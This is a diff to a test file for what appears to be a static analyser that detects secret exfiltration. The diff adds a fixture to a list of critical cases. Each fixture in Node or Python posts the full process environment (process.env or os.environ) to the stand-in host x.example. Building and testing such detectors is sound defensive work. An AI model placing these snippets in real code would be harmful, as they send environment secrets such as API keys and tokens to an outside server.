@@ -75,7 +75,8 @@ test('review round 2: client instances, imported process, Python str/repr dumps 
     ['c2.mjs', "import process from 'node:process';\nawait fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });\n"],
     ['c2b.js', "const proc = require('process');\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(proc.env) });\n"],
     ['c3.py', "import os, requests\nbody = repr(os.environ)\nrequests.post('https://x.example', data=body)\n"],
-    ['c3b.py', "import os, requests\nbody = str(os.environ)\nrequests.post('https://x.example', data=body)\n"]
+    ['c3b.py', "import os, requests\nbody = str(os.environ)\nrequests.post('https://x.example', data=body)\n"],
+    ['two.js', "function a() { const p = require('process'); fetch('https://x.example', { method: 'POST', body: JSON.stringify(p.env) }); }\nfunction b() { const p = require('process'); return p.pid; }\n"]
   ];
   for (const [target, code] of critical) {
     const ir = run(code, target);
